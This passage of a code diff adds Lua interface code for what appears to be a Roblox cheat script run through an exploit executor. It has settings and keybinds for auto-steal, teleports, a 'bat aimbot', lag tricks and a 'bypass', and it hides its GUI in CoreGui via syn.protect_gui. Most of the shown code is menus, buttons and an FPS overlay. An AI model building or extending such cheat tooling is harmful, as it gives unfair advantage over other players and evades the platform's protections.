+                previewStroke.Color = ROW_BORDER
+            else
+                previewImage.Image = cfg.id
+                previewPlaceholder.Visible = false
+                previewStroke.Color = getThemeColor()
+            end
+        end
+
+        local function animatePreview()
+            previewFrame.Size = UDim2.new(0, 56, 0, 44)
+            TS:Create(previewFrame, TweenInfo.new(0.15, Enum.EasingStyle.Back), {
+                Size = UDim2.new(0, 60, 0, 47),
+            }):Play()
+            task.delay(0.15, function()
+                TS:Create(previewFrame, TweenInfo.new(0.15), {
+                    Size = UDim2.new(0, 56, 0, 44),
+                }):Play()
+            end)
+        end
+
+        previewFrame.MouseEnter:Connect(function()
+            TS:Create(previewStroke, TweenInfo.new(0.12), {
+                Color = getThemeColor(),
+                Transparency = 0.05,
+            }):Play()
+        end)
+        previewFrame.MouseLeave:Connect(function()
+            local cfg = BACKGROUND_IMAGES[backgroundIndex]
+            local isOff = (not cfg) or (not cfg.id) or (cfg.id == "")
+            TS:Create(previewStroke, TweenInfo.new(0.12), {
+                Color = isOff and ROW_BORDER or getThemeColor(),
+                Transparency = isOff and 0.35 or 0.2,
+            }):Play()
+        end)
+
+        local options = {}
+        for _, bg in ipairs(BACKGROUND_IMAGES) do
+            table.insert(options, bg.label)
+        end
+
+        backgroundSelectorLabel = mkNeoSelector(row, BACKGROUND_IMAGES[backgroundIndex].label, options, function(selected)
+            for i, bg in ipairs(BACKGROUND_IMAGES) do
+                if bg.label == selected then
+                    applyBackground(i)
+                    updateBackgroundPreview(i)
+                    animatePreview()
+                    saveAllSettings()
+                    break
+                end
+            end
+        end)
+
+        if backgroundSelectorLabel then
+            local selContainer = backgroundSelectorLabel.Parent
+            if selContainer and selContainer:IsA("Frame") then
+                selContainer.Size = UDim2.new(0, 175, 0, 30)
+                selContainer.Position = UDim2.new(1, -183, 0.5, -15)
+            end
+        end
+
+        updateBackgroundPreview(backgroundIndex)
+    end
+
+    local configPage = contentPages["Settings"]
+
+    mkSect(configPage, "Intro")
+    do
+        local row=mkRow(configPage,38)
+        mkLabel(row,"Intro Song")
+        local choices={}
+        for i=1,#CleanHubSongs do choices[i]="Song "..i end
+        mkNeoSelector(row,"Song "..CleanHubSongIndex,choices,function(selected)
+            CleanHubSongIndex=math.clamp(tonumber(selected:match("%d+")) or 1,1,#CleanHubSongs)
+            saveAllSettings()
+        end)
+    end
+
+    mkSect(configPage, "Auto Steal")
+    setInstaGrab = mkToggle(configPage, "Auto Steal", function(on)
+        CONFIG.AUTO_STEAL_ENABLED = on
+        if on then pcall(startAutoSteal) else stopAutoSteal() end
+        updateProgressBarVisibility()
+    end)
+
+    do
+        local row = mkRow(configPage, 38)
+        mkLabel(row, "Steal Radius")
+        radInput = mkBox(row, CONFIG.STEAL_RANGE, 50, 56, function(v)
+            if v and v >= 5 and v <= 300 then
+                CONFIG.STEAL_RANGE = _floor(v+0.5)
+                Steal.StealRadius = CONFIG.STEAL_RANGE
+                radInput.Text = tostring(CONFIG.STEAL_RANGE)
+                saveAllSettings()
+            end
+        end)
+    end
+
+    do
+        local row = mkRow(configPage, 38)
+        mkLabel(row, "Steal Version")
+        autoStealVariantLabel = mkNeoSelector(row, autoStealVariantName(autoStealVariant), AUTO_STEAL_VARIANT_NAMES, function(selected)
+            autoStealVariant = autoStealVariantFromName(selected)
+            saveAllSettings()
+        end)
+    end
+
+    mkSect(configPage, "UI Settings")
+    do
+        local row = mkRow(configPage, 38)
+        mkLabel(row, "UI Scale")
+        uiScaleBox = mkBox(row, uiScaleValue, 50, 56, function(v)
+            local n = _clamp(_floor(v+0.5), 50, 150)
+            uiScaleValue = n
+            if mainUIScale then mainUIScale.Scale = n/100 end
+            saveAllSettings()
+        end)
+    end
+
+    do
+        local row = mkRow(configPage, 38)
+        mkLabel(row, "Float Scale")
+        local box = mkBox(row, _floor(floatingButtonScale * 100), 50, 56, function(v)
+            local val = _clamp(v, 50, 200)
+            floatingButtonScale = val / 100
+            applyFloatingButtonScale()
+            saveAllSettings()
+        end)
+    end
+
+    do
+        local row = mkRow(configPage, 38)
+        mkLabel(row, "Steal Bar Scale")
+        local box = mkBox(row, _floor(progressBarScale * 100), 50, 56, function(v)
+            local val = _clamp(v, 50, 200)
+            progressBarScale = val / 100
+            if pbScale then pbScale.Scale = progressBarScale end
+            saveAllSettings()
+        end)
+    end
+
+    mkSect(configPage, "Mobile Buttons")
+
+    do
+        local rowHMB = mkRow(configPage, 38)
+        mkLabel(rowHMB, "Hide Mobile Buttons")
+        local pill, dot = mkPill(rowHMB, 48)
+        local onState = (_G.AmbitiousHideMobileButtons == true)
+        local function sv(s)
+            onState = s
+            animPill(pill, dot, s)
+        end
+        sv(onState)
+        local clk = Instance.new("TextButton", pill)
+        clk.Size = UDim2.new(1,0,1,0)
+        clk.BackgroundTransparency = 1
+        clk.Text = ""
+        clk.AutoButtonColor = false
+        clk.ZIndex = 10
+        clk.MouseButton1Click:Connect(function()
+            onState = not onState
+            _G.AmbitiousHideMobileButtons = onState
+            sv(onState)
+            _G.AmbitiousApplyMobileButtonsHidden()
+            saveAllSettings()
+        end)
+    end
+
+    do
+        local ROW_H = 34
+        local GAP = 6
+        local HOLDER_H = #HIDE_BUTTONS_ITEMS * ROW_H + (#HIDE_BUTTONS_ITEMS - 1) * GAP + 8
+
+        local rowArrow = mkRow(configPage, 38)
+        mkLabel(rowArrow, "Buttons to Hide")
+
+        local listHolder = Instance.new("Frame", configPage)
+        listHolder.Name = "HideButtonsList"
+        listHolder.BackgroundTransparency = 1
+        listHolder.Size = UDim2.new(1, -4, 0, HOLDER_H)
+        listHolder.LayoutOrder = getNextOrder(configPage)
+        listHolder.ZIndex = 7
+        listHolder.ClipsDescendants = true
+        listHolder.Visible = false
+
+        local listLayout = Instance.new("UIListLayout", listHolder)
+        listLayout.Padding = UDim.new(0, GAP)
+        listLayout.SortOrder = Enum.SortOrder.LayoutOrder
+        listLayout.HorizontalAlignment = Enum.HorizontalAlignment.Center
+
+        local listPad = Instance.new("UIPadding", listHolder)
+        listPad.PaddingTop = UDim.new(0, 4)
+
+        for i, item in ipairs(HIDE_BUTTONS_ITEMS) do
+            local r = Instance.new("Frame", listHolder)
+            r.Name = "HideOpt_" .. item.key
+            r.BackgroundColor3 = ROW_BG
+            r.BackgroundTransparency = 0.7
+            r.Size = UDim2.new(1, -4, 0, 34)
+            r.BorderSizePixel = 0
+            r.LayoutOrder = i
+            r.ZIndex = 7
+            Instance.new("UICorner", r).CornerRadius = UDim.new(0, 9)
+            local rStroke = Instance.new("UIStroke", r)
+            rStroke.Color = ROW_BORDER
+            rStroke.Thickness = 1
+            rStroke.Transparency = 0.5
+
+            local lbl = Instance.new("TextLabel", r)
+            lbl.BackgroundTransparency = 1
+            lbl.Text = item.label
+            lbl.TextColor3 = Color3.fromRGB(235, 235, 240)
+            lbl.Font = Enum.Font.GothamBold
+            lbl.TextSize = 11
+            lbl.TextXAlignment = Enum.TextXAlignment.Left
+            lbl.Position = UDim2.new(0, 12, 0, 0)
+            lbl.Size = UDim2.new(1, -70, 1, 0)
+            lbl.ZIndex = 8
+
+            local startOn = _G.AmbitiousMobileHideIncluded(item.key)
+
+            local track = Instance.new("Frame", r)
+            track.Name = "Track"
+            track.Size = UDim2.new(0, 34, 0, 18)
+            track.AnchorPoint = Vector2.new(0.5, 0.5)
+            track.Position = UDim2.new(1, -48, 0.5, 0)
+            track.BackgroundColor3 = Color3.fromRGB(255,255,255)
+            track.BackgroundTransparency = startOn and 0 or 0.2
+            track.BorderSizePixel = 0
+            track.ZIndex = 8
+            Instance.new("UICorner", track).CornerRadius = UDim.new(0, 9)
+            local trackStroke = Instance.new("UIStroke", track)
+            trackStroke.Color = ROW_BORDER
+            trackStroke.Thickness = 1
+            trackStroke.Transparency = 0.45
+
+            local dot = Instance.new("Frame", track)
+            dot.Name = "Knob"
+            dot.Size = UDim2.new(0, 13, 0, 13)
+            dot.AnchorPoint = Vector2.new(0, 0)
+            dot.Position = startOn and UDim2.new(1, -16, 0.5, -6) or UDim2.new(0, 3, 0.5, -6)
+            dot.BackgroundColor3 = startOn and Color3.fromRGB(255,255,255) or Color3.fromRGB(18,18,22)
+            dot.BorderSizePixel = 0
+            dot.ZIndex = 9
+            Instance.new("UICorner", dot).CornerRadius = UDim.new(1, 0)
+
+            local clk = Instance.new("TextButton", track)
+            clk.Size = UDim2.new(1,0,1,0)
+            clk.BackgroundTransparency = 1
+            clk.Text = ""
+            clk.AutoButtonColor = false
+            clk.ZIndex = 10
+            clk.MouseButton1Click:Connect(function()
+                local on = not _G.AmbitiousMobileHideIncluded(item.key)
+                _G.AmbitiousMobileHideList[item.key] = on
+                animPill(track, dot, on)
+                _G.AmbitiousApplyMobileButtonsHidden()
+                saveAllSettings()
+            end)
+        end
+
+        local arrowBtn = Instance.new("TextButton", rowArrow)
+        arrowBtn.Size = UDim2.new(0, 28, 0, 24)
+        arrowBtn.Position = UDim2.new(1, -38, 0.5, -12)
+        arrowBtn.BackgroundColor3 = Color3.fromRGB(15,15,15)
+        arrowBtn.Text = "▼"
+        arrowBtn.TextColor3 = Color3.fromRGB(220,220,230)
+        arrowBtn.Font = Enum.Font.GothamBold
+        arrowBtn.TextSize = 14
+        arrowBtn.AutoButtonColor = false
+        arrowBtn.ZIndex = 8
+        Instance.new("UICorner", arrowBtn).CornerRadius = UDim.new(0, 6)
+        local ex = false
+        arrowBtn.MouseButton1Click:Connect(function()
+            ex = not ex
+            listHolder.Visible = ex
+            arrowBtn.Text = ex and "▲" or "▼"
+        end)
+    end
+
+    mkSect(configPage, "Config Management")
+
+    do
+        local row = mkRow(configPage, 44)
+        row.Size = UDim2.new(1, 0, 0, 44)
+        local saveBtn = Instance.new("TextButton", row)
+        saveBtn.Size = UDim2.new(1, -20, 0.82, 0)
+        saveBtn.Position = UDim2.new(0, 10, 0.09, 0)
+        saveBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+        saveBtn.BorderSizePixel = 0
+        saveBtn.Text = ""
+        saveBtn.AutoButtonColor = false
+        saveBtn.ZIndex = 8
+        Instance.new("UICorner", saveBtn).CornerRadius = UDim.new(1, 0)
+
+        local saveGrad = Instance.new("UIGradient", saveBtn)
+        saveGrad.Rotation = 90
+        saveGrad.Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0.00, Color3.fromRGB(120, 120, 130)),
+            ColorSequenceKeypoint.new(0.50, Color3.fromRGB(60, 60, 70)),
+            ColorSequenceKeypoint.new(1.00, Color3.fromRGB(20, 20, 26)),
+        })
+
+        local saveStroke = Instance.new("UIStroke", saveBtn)
+        saveStroke.Color = Color3.fromRGB(200, 200, 215)
+        saveStroke.Thickness = 1.5
+        saveStroke.Transparency = 0.35
+
+        local saveLbl = Instance.new("TextLabel", saveBtn)
+        saveLbl.Size = UDim2.new(1, 0, 1, 0)
+        saveLbl.BackgroundTransparency = 1
+        saveLbl.Text = "SAVE CONFIG"
+        saveLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+        saveLbl.Font = Enum.Font.GothamBlack
+        saveLbl.TextSize = 13
+        saveLbl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+        saveLbl.TextStrokeTransparency = 0.55
+        saveLbl.ZIndex = 9
+
+        saveBtn.MouseEnter:Connect(function()
+            TS:Create(saveBtn, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+                Size = UDim2.new(1, -12, 0.92, 0),
+                Position = UDim2.new(0, 6, 0.04, 0),
+            }):Play()
+            TS:Create(saveStroke, TweenInfo.new(0.14), {Transparency = 0.05}):Play()
+        end)
+        saveBtn.MouseLeave:Connect(function()
+            TS:Create(saveBtn, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+                Size = UDim2.new(1, -20, 0.82, 0),
+                Position = UDim2.new(0, 10, 0.09, 0),
+            }):Play()
+            TS:Create(saveStroke, TweenInfo.new(0.14), {Transparency = 0.35}):Play()
+        end)
+        saveBtn.MouseButton1Click:Connect(function()
+            local ok = saveAllSettings()
+            saveLbl.Text = ok and "SAVED ✓" or "ERROR"
+            task.delay(1.2, function()
+                if saveLbl and saveLbl.Parent then saveLbl.Text = "SAVE CONFIG" end
+            end)
+        end)
+    end
+
+    do
+        local row = mkRow(configPage, 44)
+        row.Size = UDim2.new(1, 0, 0, 44)
+        local resetPosBtn = Instance.new("TextButton", row)
+        resetPosBtn.Size = UDim2.new(1, -20, 0.82, 0)
+        resetPosBtn.Position = UDim2.new(0, 10, 0.09, 0)
+        resetPosBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+        resetPosBtn.BorderSizePixel = 0
+        resetPosBtn.Text = ""
+        resetPosBtn.AutoButtonColor = false
+        resetPosBtn.ZIndex = 8
+        Instance.new("UICorner", resetPosBtn).CornerRadius = UDim.new(1, 0)
+
+        local resetGrad = Instance.new("UIGradient", resetPosBtn)
+        resetGrad.Rotation = 90
+        resetGrad.Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0.00, Color3.fromRGB(80, 90, 110)),
+            ColorSequenceKeypoint.new(0.50, Color3.fromRGB(45, 55, 75)),
+            ColorSequenceKeypoint.new(1.00, Color3.fromRGB(18, 22, 32)),
+        })
+
+        local resetStroke = Instance.new("UIStroke", resetPosBtn)
+        resetStroke.Color = Color3.fromRGB(150, 175, 210)
+        resetStroke.Thickness = 1.5
+        resetStroke.Transparency = 0.35
+
+        local resetLbl = Instance.new("TextLabel", resetPosBtn)
+        resetLbl.Size = UDim2.new(1, 0, 1, 0)
+        resetLbl.BackgroundTransparency = 1
+        resetLbl.Text = "RESET POSITIONS"
+        resetLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+        resetLbl.Font = Enum.Font.GothamBlack
+        resetLbl.TextSize = 13
+        resetLbl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+        resetLbl.TextStrokeTransparency = 0.55
+        resetLbl.ZIndex = 9
+
+        resetPosBtn.MouseEnter:Connect(function()
+            TS:Create(resetPosBtn, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+                Size = UDim2.new(1, -12, 0.92, 0),
+                Position = UDim2.new(0, 6, 0.04, 0),
+            }):Play()
+            TS:Create(resetStroke, TweenInfo.new(0.14), {Transparency = 0.05}):Play()
+        end)
+        resetPosBtn.MouseLeave:Connect(function()
+            TS:Create(resetPosBtn, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+                Size = UDim2.new(1, -20, 0.82, 0),
+                Position = UDim2.new(0, 10, 0.09, 0),
+            }):Play()
+            TS:Create(resetStroke, TweenInfo.new(0.14), {Transparency = 0.35}):Play()
+        end)
+
+        local resetDebounce = false
+        resetPosBtn.MouseButton1Click:Connect(function()
+            if resetDebounce then return end
+            resetDebounce = true
+            resetFloatingPositions()
+            resetLbl.Text = "RESET ✓"
+            task.delay(1.2, function()
+                if resetLbl and resetLbl.Parent then
+                    resetLbl.Text = "RESET POSITIONS"
+                    resetDebounce = false
+                end
+            end)
+        end)
+    end
+
+    do
+        local row = mkRow(configPage, 44)
+        row.Size = UDim2.new(1, 0, 0, 44)
+        local delBtn = Instance.new("TextButton", row)
+        delBtn.Size = UDim2.new(1, -20, 0.82, 0)
+        delBtn.Position = UDim2.new(0, 10, 0.09, 0)
+        delBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+        delBtn.BorderSizePixel = 0
+        delBtn.Text = ""
+        delBtn.AutoButtonColor = false
+        delBtn.ZIndex = 8
+        Instance.new("UICorner", delBtn).CornerRadius = UDim.new(1, 0)
+
+        local delGrad = Instance.new("UIGradient", delBtn)
+        delGrad.Rotation = 90
+        delGrad.Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0.00, Color3.fromRGB(180, 45, 80)),
+            ColorSequenceKeypoint.new(0.50, Color3.fromRGB(120, 25, 55)),
+            ColorSequenceKeypoint.new(1.00, Color3.fromRGB(60, 10, 30)),
+        })
+
+        local delStroke = Instance.new("UIStroke", delBtn)
+        delStroke.Color = Color3.fromRGB(255, 130, 170)
+        delStroke.Thickness = 1.5
+        delStroke.Transparency = 0.35
+
+        local delLbl = Instance.new("TextLabel", delBtn)
+        delLbl.Size = UDim2.new(1, 0, 1, 0)
+        delLbl.BackgroundTransparency = 1
+        delLbl.Text = "DELETE SETTINGS"
+        delLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+        delLbl.Font = Enum.Font.GothamBlack
+        delLbl.TextSize = 13
+        delLbl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+        delLbl.TextStrokeTransparency = 0.55
+        delLbl.ZIndex = 9
+
+        delBtn.MouseEnter:Connect(function()
+            TS:Create(delBtn, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+                Size = UDim2.new(1, -12, 0.92, 0),
+                Position = UDim2.new(0, 6, 0.04, 0),
+            }):Play()
+            TS:Create(delStroke, TweenInfo.new(0.14), {Transparency = 0.05}):Play()
+        end)
+        delBtn.MouseLeave:Connect(function()
+            TS:Create(delBtn, TweenInfo.new(0.14, Enum.EasingStyle.Quad), {
+                Size = UDim2.new(1, -20, 0.82, 0),
+                Position = UDim2.new(0, 10, 0.09, 0),
+            }):Play()
+            TS:Create(delStroke, TweenInfo.new(0.14), {Transparency = 0.35}):Play()
+        end)
+
+        local deleteState = 0
+        local originalDeleteText = "DELETE SETTINGS"
+        local delDebounce = false
+        delBtn.MouseButton1Click:Connect(function()
+            if delDebounce then return end
+            if deleteState == 0 then
+                deleteState = 1
+                delLbl.Text = "CONFIRM?"
+                delGrad.Color = ColorSequence.new({
+                    ColorSequenceKeypoint.new(0.00, Color3.fromRGB(230, 70, 100)),
+                    ColorSequenceKeypoint.new(0.50, Color3.fromRGB(180, 40, 70)),
+                    ColorSequenceKeypoint.new(1.00, Color3.fromRGB(90, 15, 40)),
+                })
+                task.delay(2, function()
+                    if delBtn and delBtn.Parent and deleteState == 1 then
+                        deleteState = 0
+                        delLbl.Text = originalDeleteText
+                        delGrad.Color = ColorSequence.new({
+                            ColorSequenceKeypoint.new(0.00, Color3.fromRGB(180, 45, 80)),
+                            ColorSequenceKeypoint.new(0.50, Color3.fromRGB(120, 25, 55)),
+                            ColorSequenceKeypoint.new(1.00, Color3.fromRGB(60, 10, 30)),
+                        })
+                    end
+                end)
+            elseif deleteState == 1 then
+                delDebounce = true
+                local success = pcall(resetToFactoryDefaults)
+                delLbl.Text = success and "DELETED ✓" or "ERROR"
+                deleteState = 0
+                task.delay(1.5, function()
+                    if delLbl and delLbl.Parent then
+                        delLbl.Text = originalDeleteText
+                        delGrad.Color = ColorSequence.new({
+                            ColorSequenceKeypoint.new(0.00, Color3.fromRGB(180, 45, 80)),
+                            ColorSequenceKeypoint.new(0.50, Color3.fromRGB(120, 25, 55)),
+                            ColorSequenceKeypoint.new(1.00, Color3.fromRGB(60, 10, 30)),
+                        })
+                        delDebounce = false
+                    end
+                end)
+            end
+        end)
+    end
+
+    local keyPage = contentPages["Keybinds"]
+    mkSect(keyPage, "Keybinds")
+    addKeybindRow(keyPage, "Carry Mode", KB.CarryToggle)
+    addKeybindRow(keyPage, "Lagger Mode", KB.LaggerMode)
+    addKeybindRow(keyPage, "Auto Left", KB.AutoLeft)
+    addKeybindRow(keyPage, "Auto Right", KB.AutoRight)
+    addKeybindRow(keyPage, "Auto Bat", KB.AutoBat)
+    addKeybindRow(keyPage, "TP BAT", KB.TPBat)
+    addKeybindRow(keyPage, "Bat Bypass", KB.BatV2)
+    addKeybindRow(keyPage, "Insta Reset", KB.InstaReset)
+    addKeybindRow(keyPage, "TP Down", KB.TPFloor)
+    addKeybindRow(keyPage, "Drop Brainrot", KB.DropBrainrot)
+    addKeybindRow(keyPage, "Hide GUI", KB.GuiHide)
+
+    local spacer = Instance.new("Frame", keyPage)
+    spacer.Size = UDim2.new(1, 0, 0, 16)
+    spacer.BackgroundTransparency = 1
+    spacer.LayoutOrder = getNextOrder(keyPage)
+    spacer.ZIndex = 7
+
+    pbFrame = Instance.new("Frame", gui)
+    pbFrame.Size = UDim2.new(0, 320, 0, 70)
+    pbFrame.Position = UDim2.new(0.5, -160, 1, -60)
+    pbFrame.BackgroundColor3 = Color3.fromRGB(10,10,10)
+    pbFrame.BackgroundTransparency = 0
+    pbFrame.BorderSizePixel = 0
+    pbFrame.Active = true
+    pbFrame.ClipsDescendants = true
+    pbFrame.Visible = CONFIG.AUTO_STEAL_ENABLED
+    pbFrame.ZIndex = 10
+
+    backgroundImagePB = Instance.new("ImageLabel", pbFrame)
+    backgroundImagePB.Name = "BackgroundImagePB"
+    backgroundImagePB.Size = UDim2.new(1, 0, 1, 0)
+    backgroundImagePB.Position = UDim2.new(0, 0, 0, 0)
+    backgroundImagePB.BackgroundTransparency = 1
+    backgroundImagePB.BorderSizePixel = 0
+    backgroundImagePB.Image = ""
+    backgroundImagePB.ScaleType = Enum.ScaleType.Crop
+    backgroundImagePB.ImageTransparency = 1
+    backgroundImagePB.ZIndex = 1
+    Instance.new("UICorner", backgroundImagePB).CornerRadius = UDim.new(0, 14)
+
+    pbScale = Instance.new("UIScale", pbFrame)
+    pbScale.Scale = progressBarScale
+
+    if savedProgressBarPos then
+        pbFrame.Position = UDim2.new(
+            savedProgressBarPos.XScale or 0.5,
+            savedProgressBarPos.XOffset or -160,
+            savedProgressBarPos.YScale or 1,
+            savedProgressBarPos.YOffset or -60
+        )
+    end
+
+    local corner = Instance.new("UICorner", pbFrame)
+    corner.CornerRadius = UDim.new(0, 14)
+
+    fpsNeon = Instance.new("TextLabel", pbFrame)
+    fpsNeon.Name = "FPSNeon"
+    fpsNeon.Size = UDim2.new(1, -20, 0, 14)
+    fpsNeon.Position = UDim2.new(0, 12, 0, 6)
+    fpsNeon.BackgroundTransparency = 1
+    fpsNeon.Text = "--FPS · --ms"
+    fpsNeon.TextColor3 = Color3.fromRGB(210, 210, 220)
+    fpsNeon.Font = Enum.Font.SciFi
+    fpsNeon.TextSize = 11
+    fpsNeon.TextXAlignment = Enum.TextXAlignment.Left
+    fpsNeon.TextStrokeTransparency = 1
+    fpsNeon.ZIndex = 13
+
+    local progressRow = Instance.new("Frame", pbFrame)
+    progressRow.Name = "ProgressRow"
+    progressRow.Size = UDim2.new(1, -24, 0, 14)
+    progressRow.Position = UDim2.new(0, 12, 0, 28)
+    progressRow.BackgroundTransparency = 1
+    progressRow.ZIndex = 11
+
+    local fillRegion = Instance.new("Frame", progressRow)
+    fillRegion.Name = "FillRegion"
+    fillRegion.Size = UDim2.new(1, 0, 1, 0)
+    fillRegion.BackgroundColor3 = Color3.fromRGB(20,20,25)
+    fillRegion.BackgroundTransparency = 0.25
+    fillRegion.BorderSizePixel = 0
+    fillRegion.ClipsDescendants = true
+    fillRegion.ZIndex = 12
+    Instance.new("UICorner", fillRegion).CornerRadius = UDim.new(0, 7)
+
+    progressFill = Instance.new("Frame", fillRegion)
+    progressFill.Size = UDim2.new(0, 0, 1, 0)
+    progressFill.Position = UDim2.new(0, 0, 0, 0)
+    progressFill.BackgroundColor3 = Color3.fromRGB(210, 210, 220)
+    progressFill.BorderSizePixel = 0
+    progressFill.ZIndex = 13
+    Instance.new("UICorner", progressFill).CornerRadius = UDim.new(0, 7)
+
+    local fillGrad = Instance.new("UIGradient", progressFill)
+    fillGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0.00, Color3.fromRGB(150, 150, 160)),
+        ColorSequenceKeypoint.new(0.50, Color3.fromRGB(210, 210, 220)),
+        ColorSequenceKeypoint.new(1.00, Color3.fromRGB(230, 230, 235)),
+    })
+    fillGrad.Rotation = 0
+
+    progressPct = Instance.new("TextLabel", fillRegion)
+    progressPct.Size = UDim2.new(1, 0, 1, 0)
+    progressPct.Position = UDim2.new(0, 0, 0, 0)
+    progressPct.BackgroundTransparency = 1
+    progressPct.Text = "0%"
+    progressPct.TextColor3 = Color3.fromRGB(255,255,255)
+    progressPct.Font = Enum.Font.SciFi
+    progressPct.TextSize = 10
+    progressPct.TextStrokeColor3 = Color3.fromRGB(0,0,0)
+    progressPct.TextStrokeTransparency = 0.3
+    progressPct.ZIndex = 16
+
+    drag(pbFrame)
+
+    task.spawn(function()
+        local lastFrame = _tick()
+        local fpsSamples = {}
+        local fpsAvg = 60
+        RunService.RenderStepped:Connect(function()
+            local now = _tick()
+            local dt = now - lastFrame
+            lastFrame = now
+            if dt > 0 then
+                table.insert(fpsSamples, 1 / dt)
+                if #fpsSamples > 30 then table.remove(fpsSamples, 1) end
+                local sum = 0
+                for _, v in ipairs(fpsSamples) do sum = sum + v end
+                fpsAvg = sum / #fpsSamples
+            end
+        end)
+        while true do
+            local ping = 0
+            pcall(function() ping = LP:GetNetworkPing() * 1000 end)
+            if fpsNeon then
+                fpsNeon.Text = string.format("%dFPS · %dms", _floor(fpsAvg + 0.5), _floor(ping + 0.5))
+            end
+            task.wait(0.75)
+        end
+    end)
+
+    drag(main)
+end
+
+function createMobilePanel()
+    local panel = Instance.new("ScreenGui")
+    panel.Name = "FictionHubMobilePanel"
+    panel.ResetOnSpawn = false
+    panel.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+    pcall(function() if syn and syn.protect_gui then syn.protect_gui(panel) end end)
+    local okPanel = pcall(function() panel.Parent = game:GetService("CoreGui") end)
+    if not okPanel then panel.Parent = LP:WaitForChild("PlayerGui") end
+
+    local BTN_W, BTN_H = 60, 60
+    local GAP = 8
+    local COLUMNS = 2
+    local ROWS = 4
+    local PANEL_W = BTN_W * COLUMNS + GAP * (COLUMNS - 1)
+    local PANEL_H = BTN_H * ROWS + (GAP + 10) * (ROWS - 1)
+
+    local container = Instance.new("Frame", panel)
+    container.Name = "FloatingPanel"
+    container.Size = UDim2.new(0, PANEL_W, 0, PANEL_H)
+    container.Position = UDim2.new(0, 10, 0, 0)
+    container.BackgroundTransparency = 1
+    container.BorderSizePixel = 0
+    container.Active = true
+    container.Selectable = true
+    container.ClipsDescendants = false
+
+    local containerScale = Instance.new("UIScale", container)
+    containerScale.Scale = floatingButtonScale
+    table.insert(_floatingUIScales, containerScale)
+
+    local btnContainer = Instance.new("Frame", container)
+    btnContainer.Name = "ButtonsContainer"
+    btnContainer.Size = UDim2.new(1, 0, 1, 0)
+    btnContainer.BackgroundTransparency = 1
+    btnContainer.ClipsDescendants = false
+
+    local WHITE = Color3.fromRGB(255, 255, 255)
+    local INACTIVE_BG = Color3.fromRGB(8,8,10)
+
+    local buttons = {}
+    local buttonNames = {"DropBR", "AutoLeft", "AutoBat", "AutoRight", "TpDown", "Carry", "Lagger1", "Lagger2"}
+    local buttonTexts = {"DROP\nBR", "AUTO\nLEFT", "BAT\nAIMBOT", "AUTO\nRIGHT", "TP\nDOWN", "CARRY\nSPD", "LAGGER\nNORMAL", "LAGGER\nCARRY"}
+
+    local function createButton(name, text, order, isToggle, callback)
+        local btn = Instance.new("TextButton", btnContainer)
+        btn.Name = name
+        btn.Size = UDim2.new(0, BTN_W, 0, BTN_H)
+        btn.BackgroundColor3 = INACTIVE_BG
+        btn.BorderSizePixel = 0
+        btn.Text = ""
+        btn.AutoButtonColor = false
+        btn.ZIndex = 10
+
+        local savedPos = savedButtonPositions[name]
+        if savedPos then
+            btn.Position = UDim2.new(0, savedPos.X or 0, 0, savedPos.Y or 0)
+        else
+            local defX, defY = getDefaultButtonPosition(name)
+            btn.Position = UDim2.new(0, defX, 0, defY)
+        end
+
+        btn.BackgroundColor3 = INACTIVE_BG
+        Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 10)
+
+        local bgGrad = Instance.new("UIGradient", btn)
+        bgGrad.Name = "BtnGrad"
+        bgGrad.Rotation = 90
+        bgGrad.Color = ColorSequence.new({
+            ColorSequenceKeypoint.new(0.00, Color3.fromRGB(70, 70, 78)),
+            ColorSequenceKeypoint.new(0.35, Color3.fromRGB(28, 28, 34)),
+            ColorSequenceKeypoint.new(0.70, Color3.fromRGB(10, 10, 14)),
+            ColorSequenceKeypoint.new(1.00, Color3.fromRGB(0, 0, 0)),
+        })
+
+        local stroke = Instance.new("UIStroke", btn)
+        stroke.Color = Color3.fromRGB(70,70,78)
+        stroke.Thickness = 1
+        stroke.Transparency = 0.45
+        stroke.Name = "NormalStroke"
+
+        local label = Instance.new("TextLabel", btn)
+        label.Name = "TextLabel"
+        label.Size = UDim2.new(1, 0, 1, 0)
+        label.BackgroundTransparency = 1
+        label.Text = text
+        label.TextColor3 = Color3.fromRGB(255, 255, 255)
+        label.Font = Enum.Font.GothamBlack
+        label.TextSize = 10
+        label.TextWrapped = true
+        label.ZIndex = 11
+
+        local active = false
+        local function setActive(state)
+            active = state
+            btn:SetAttribute("MobActive", state and true or false)
+            paintFloatingBtn(btn, state)
+        end
+        setActive(false)
+
+        local dragging = false
+        local hasMoved = false
+        local dragStart = nil
+        local startPos = nil
+        local movedDistance = 0
+
+        local function onInputBegan(input)
+            if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+                dragging = true
+                hasMoved = false
+                movedDistance = 0
+                dragStart = input.Position
+                startPos = btn.Position
+                _isDraggingButton = true
+            end
+        end
+
+        local function onInputChanged(input)
+            if not dragging then return end
+            if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+                local delta = input.Position - dragStart
+                movedDistance = delta.Magnitude
+                if editModeEnabled and not uiLocked then
+                    hasMoved = true
+                    btn.Position = UDim2.new(0, startPos.X.Offset + delta.X, 0, startPos.Y.Offset + delta.Y)
+                end
+            end
+        end
+
+        local function onInputEnded(input)
+            if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+                if dragging then
+                    if movedDistance < 3 then
+                        if isToggle then
+                            if editModeEnabled and not uiLocked then
+                                if callback then callback(function() end) end
+                            else
